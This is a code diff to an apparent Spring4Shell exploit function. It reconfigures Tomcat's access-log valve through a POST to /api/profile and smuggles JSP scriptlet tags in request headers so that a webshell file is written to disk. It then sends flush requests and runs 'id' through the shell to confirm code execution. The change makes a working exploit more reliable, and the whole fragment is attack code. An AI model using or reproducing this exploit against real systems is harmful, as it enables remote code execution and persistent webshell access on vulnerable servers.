@@ -88,22 +88,28 @@ export async function exploitSpring4shell() {
   body.set(`${prefix}.prefix`, WEBSHELL_NAME);
   body.set(`${prefix}.fileDateFormat`, "");
 
+  // The JSP tags are injected via these request headers: the valve's access-log
+  // pattern renders %{c2}i/%{c1}i/%{suffix}i from the headers OF THE REQUEST
+  // BEING LOGGED. Every request whose log line lands in the JSP must carry them,
+  // or Tomcat writes "-" for a missing header and the file becomes inert text.
+  const injectHeaders = { suffix: "%>//", c1: "Runtime", c2: "<%" };
+
   // 1. Reconfigure the valve.
   await fetch(`${TARGET_URL}/api/profile`, {
     method: "POST",
     headers: {
       "Content-Type": "application/x-www-form-urlencoded",
-      suffix: "%>//",
-      c1: "Runtime",
-      c2: "<%",
+      ...injectHeaders,
     },
     body: body.toString(),
   }).catch(() => {});
 
-  // 2. Generate a couple of requests so the valve flushes the JSP to disk,
-  //    then verify the shell is live (retry — the write can lag the request).
+  // 2. Flush requests to make the valve write the JSP to disk. These MUST carry
+  //    the injection headers too — the header-bearing request is what renders
+  //    the real <% ... %> scriptlet into shell.jsp. Then verify the shell is
+  //    live (retry — the write can lag the request).
   for (let i = 0; i < 8; i++) {
-    await fetch(`${TARGET_URL}/api/health`).catch(() => {});
+    await fetch(`${TARGET_URL}/api/health`, { headers: injectHeaders }).catch(() => {});
     const check = await runWebshell("id");
     if (/uid=/.test(check.output)) {
       return { webshellUrl: WEBSHELL_URL, live: true, whoami: check.output.split("\n")[0] };
